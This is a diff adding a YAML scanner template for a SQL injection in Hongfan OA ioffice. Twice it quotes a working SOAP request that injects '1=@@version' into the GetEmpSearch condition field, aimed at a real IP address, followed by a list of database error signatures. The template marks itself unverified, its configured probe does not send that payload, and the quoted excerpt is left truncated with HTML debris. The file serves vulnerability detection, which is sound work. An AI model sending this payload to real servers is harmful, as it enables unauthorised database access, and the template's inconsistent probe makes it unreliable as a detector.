@@ -1,0 +1,122 @@
+Id:
+VulnIde: 'vuln-Tss-4544'
+Name: '红帆 OA ioffice SQL 注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/ioffice/Login.aspx?ReturnUrl=%2fiOffice%2fdefault.aspx'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】红帆 OA ioffice SQL 注入漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /iOffice/prg/set/wss/udfmr.asmx HTTP/1.1
+  Host: 121.26.1.234:8004
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/103.0.0.0 Safari/537.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9,en-US;q=0.8,en;q=0.7
+  Cache-Control: no-cache
+  Connection: close
+  Content-Type: application/soap+xml; charset=utf-8
+  Origin: http://121.26.1.234:8004
+  Pragma: no-cache
+  Referer: http://121.26.1.234:8004/ioffice/Login.aspx?ReturnUrl=%2fiOffice%2fdefault.aspx
+  Upgrade-Insecure-Requests: 1
+  Content-Length: 383
+  <?xml version="1.0" encoding="utf-8"?>
+  <soap12:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap12="http://www.w3.org/2003/05/soap-envelope">
+   <soap12:Body>
+   <GetEmpSearch xmlns="http://tempuri.org/ioffice/udfmr">
+   <condition>1=@@version</condition>
+   </GetEmpSearch>
+   </soap12:Body>
+  </soap12:Envelope>%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E%3Ca href="http://111.59
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-4623）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=104623
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 红帆 OA ioffice SQL 注入漏洞
+    Description: |
+      【语料描述】红帆 OA ioffice SQL 注入漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /iOffice/prg/set/wss/udfmr.asmx HTTP/1.1
+      Host: 121.26.1.234:8004
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/103.0.0.0 Safari/537.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9,en-US;q=0.8,en;q=0.7
+      Cache-Control: no-cache
+      Connection: close
+      Content-Type: application/soap+xml; charset=utf-8
+      Origin: http://121.26.1.234:8004
+      Pragma: no-cache
+      Referer: http://121.26.1.234:8004/ioffice/Login.aspx?ReturnUrl=%2fiOffice%2fdefault.aspx
+      Upgrade-Insecure-Requests: 1
+      Content-Length: 383
+      <?xml version="1.0" encoding="utf-8"?>
+      <soap12:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap12="http://www.w3.org/2003/05/soap-envelope">
+       <soap12:Body>
+       <GetEmpSearch xmlns="http://tempuri.org/ioffice/udfmr">
+       <condition>1=@@version</condition>
+       </GetEmpSearch>
+       </soap12:Body>
+      </soap12:Envelope>%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E%3Ca href="http://111.59
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-4623）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-4623)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-4623). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
